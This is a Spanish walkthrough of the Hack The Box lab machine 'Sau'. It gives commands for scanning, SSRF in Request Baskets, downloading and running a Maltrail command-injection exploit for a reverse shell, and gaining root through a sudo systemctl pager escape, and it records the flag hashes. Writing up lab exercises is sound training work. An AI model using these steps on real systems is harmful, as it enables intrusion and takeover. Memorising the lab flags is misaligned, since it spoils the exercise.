@@ -1,0 +1,182 @@
+IP > 10.129.229.26
+
+1️⃣ Enumerar los servicios con NMAP
+
+    sudo nmap -sVC 10.129.229.26 -Pn
+
+        PORT      STATE    SERVICE VERSION
+        22/tcp    open     ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
+        | ssh-hostkey: 
+        |   3072 aa:88:67:d7:13:3d:08:3a:8a:ce:9d:c4:dd:f3:e1:ed (RSA)
+        |   256 ec:2e:b1:05:87:2a:0c:7d:b1:49:87:64:95:dc:8a:21 (ECDSA)
+        |_  256 b3:0c:47:fb:a2:f2:12:cc:ce:0b:58:82:0e:50:43:36 (ED25519)
+        80/tcp    filtered http
+        55555/tcp open     http    Golang net/http server
+        |_http-title: Did not follow redirect to /web
+        | fingerprint-strings: 
+        |   FourOhFourRequest: 
+        |     HTTP/1.0 400 Bad Request
+        |     Content-Type: text/plain; charset=utf-8
+        |     X-Content-Type-Options: nosniff
+        |     Date: Thu, 26 Nov 2026 14:23:14 GMT
+        |     Content-Length: 75
+        |     invalid basket name; the name does not match pattern: ^[wd-_\.]{1,250}$
+        |   GenericLines, Help, LPDString, RTSPRequest, SIPOptions, SSLSessionReq, Socks5: 
+        |     HTTP/1.1 400 Bad Request
+        |     Content-Type: text/plain; charset=utf-8
+        |     Connection: close
+        |     Request
+        |   GetRequest: 
+        |     HTTP/1.0 302 Found
+        |     Content-Type: text/html; charset=utf-8
+        |     Location: /web
+        |     Date: Thu, 26 Nov 2026 14:22:58 GMT
+        |     Content-Length: 27
+        |     href="/web">Found</a>.
+        |   HTTPOptions: 
+        |     HTTP/1.0 200 OK
+        |     Allow: GET, OPTIONS
+        |     Date: Thu, 26 Nov 2026 14:22:58 GMT
+        |     Content-Length: 0
+        |   OfficeScan: 
+        |     HTTP/1.1 400 Bad Request: missing required Host header
+        |     Content-Type: text/plain; charset=utf-8
+        |     Connection: close
+        |_    Request: missing required Host header
+
+2️⃣ Añadir el nombre del dominio a la IP
+
+    sudo nano /etc/hosts
+
+        10.129.229.26 sau.htb
+
+3️⃣ Abrir en el navegador la uri del puerto 80 
+
+    Dado que el puerto 80 está filtrado, comenzamos nuestra enumeración navegando al puerto 55555 y observamos que hay una instancia de Request Baskets en ejecución. 
+    
+    Request Baskets es un servicio web para recopilar solicitudes HTTP arbitrarias e inspeccionarlas mediante una API RESTful o una interfaz web sencilla.
+
+        http://sau.htb:55555/web
+
+    Tiene la versión Version: 1.2.1
+
+4️⃣ Búsqueda de vulnerabilidades
+
+    Viendo en internet revela que es vulnerable a Server-Side Request Forgery (SSRF)
+    
+    La vulnerabilidad es CVE-2023-27163 a través del componente /api/basket/{name}.
+
+    Esta vulnerabilidad permite a los atacantes acceder a los recursos de la red y a información mediante una solicitud API manipulada. 
+
+    Se va a crear un nuevo basket para intentar aprovechar la vulnerabilidad SSRF y enumerar los servicios internos que se ejecutan en la máquina. 
+
+5️⃣ Crear una basket
+
+    Para comprobar si la petición es vulnerable, iniciamos un listener Netcat en el puerto 80
+
+        nc -lnvp 80
+
+    A continuación, enviamos una solicitud HTTP a nuestra dirección IP. 
+
+        Basket 'qznbwhy' is successfully created!
+
+        Your token is: yr9_M-m24Ktj4oMLlDeiBBblIfSU8qvHleuYu4lZMC2B
+
+    Para ello, debemos modificar la URL de la request dentro del "basket" creado, de modo que coincida con la dirección IP de nuestra máquina de ataque.
+
+    Hacemos clic en el icono de engranaje, situado en la esquina superior izquierda de nuestra basket, para acceder a los ajustes de configuración.
+
+    Modificamos el campo de Forward URL por nuestra IP local: 
+
+        http://10.10.14.79
+
+    Ahora enviaremos una petición GET a nuestra basket creado y veremos si recibimos algo en nuestro listener de Netcat.
+
+        curl http://10.129.229.26:55555/qznbwhy
+
+            listening on [any] 80 ...
+            connect to [10.10.14.79] from (UNKNOWN) [10.129.229.26] 60736
+            GET / HTTP/1.1
+            Host: 10.10.14.79
+            User-Agent: curl/8.22.0
+            Accept: */*
+            X-Do-Not-Forward: 1
+            Accept-Encoding: gzip
+
+    Dado que hemos descubierto que la instancia es vulnerable y el escaneo con Nmap mostró el puerto 80 como filtrado, podemos utilizar esto para comprobar qué servicio se ejecuta en dicho puerto.
+
+    Volvemos a configurar la configuración de proxy y se establecerá la siguiente URL: 
+
+        http://127.0.0.1:80
+
+    También se activarán las siguientes configuraciones: 
+
+        · Proxy Response
+            Permite que el «basket» (contenedor) actúe como un proxy completo. 
+            En este caso, se ignora la configuración de las respuestas del «basket».
+
+        Expand Forward Path
+            Con esta opción, la ruta URL de reenvío se expandirá cuando la solicitud HTTP original contenga una ruta compuesta.
+
+    Aplicamos y accedemos al basket de nuevo desde el navegador. Accederemos a la siguiente ruta: 
+
+        http://10.129.229.26:55555/qznbwhy
+
+    Aquí vemos una instancia de Maltrail en ejecución. 
+    
+    Al observar el pie de página, podemos ver que la versión que se está ejecutando es Maltrail (v0.53). 
+    
+    Una búsqueda rápida en Google revela que esta versión es vulnerable a esta inyección de comandos del sistema operativo sin necesidad de autenticación.
+
+6️⃣ Obtención de una shell en la máquina
+
+    Descargar el exploit en nuestro local
+
+        curl -s https://www.exploit-db.com/download/51676 > exploit.py
+
+    Ejecutamos in listener con la que se interactuará con la reverse shell
+
+        nc -lvnp 4444
+
+    Ahora se ejecuta el exploit prorporcionando la IP de nuestra máquina local y el puerto de escucha, así como la URL del colector del basket creado anteriormente. 
+
+        python3 exploit.py 10.10.14.79 4444 http://10.129.229.26:55555/qznbwhy
+
+    Y obtendremos una reverse shell
+
+7️⃣ Estabilizar la shell 
+
+    script /dev/null -c bash
+    # Ctrl + z
+    stty -raw echo; fg
+    # Enter (Return) x2
+
+8️⃣ Obtenemos la user.txt
+
+    434b7abe8bbe66797bfcd33fe8c594a4
+
+9️⃣ Ver la ruta completa del binario
+
+    sudo -l
+
+    (ALL : ALL) NOPASSWD: /usr/bin/systemctl status trail.service
+
+1️⃣0️⃣ Buscar vulnerabilidad 
+
+    Se ha encontrado la vulnerabilidad CVE-2023-26604
+
+1️⃣1️⃣ Ejecutar la vulnerabilidad
+
+    Se ejecuta la ruta anterior con permisos de superusuario:
+
+        sudo /usr/bin/systemctl status trail.service
+
+    Luego en la línea - (press RETURN) introducimos lo siguiente y pulsamos intro: 
+
+        !/bin/bash
+
+    Y obtendremos una shell con permisos root
+
+1️⃣2️⃣ Obtenemos la root.txt
+
+    b414173747a8a58227ca2a39ae14b5de
